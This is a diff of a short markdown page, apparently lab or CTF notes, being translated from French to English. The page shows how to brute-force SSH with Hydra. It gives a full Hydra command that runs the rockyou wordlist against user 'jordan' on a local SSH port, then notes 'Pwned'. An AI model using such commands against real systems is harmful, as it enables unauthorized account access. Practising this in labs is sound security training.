@@ -2,19 +2,19 @@
 icon: terminal
 ---
 
-# SSH - Attaque par force brute
+# SSH - Brute Force Attack
 
-1. Lancez une attaque par force brute avec **Hydra** :
+1. Launch a brute force attack with **Hydra**:
 
 ```bash
-hydra -l jordan -P /chemin/vers/wordlists/rockyou.txt ssh://127.0.0.1 -s 2222 -t 15
+hydra -l jordan -P /path/to/wordlists/rockyou.txt ssh://127.0.0.1 -s 2222 -t 15
 ```
 
 2. Pwned : )
 
 <figure><img src="../../.gitbook/assets/Pasted image 20230809191938.png" alt=""><figcaption></figcaption></figure>
 
-**Attaque par force brute SSH**
+**SSH brute force with common user and password wordlists**
 
 {% code overflow="wrap" %}
 ```bash
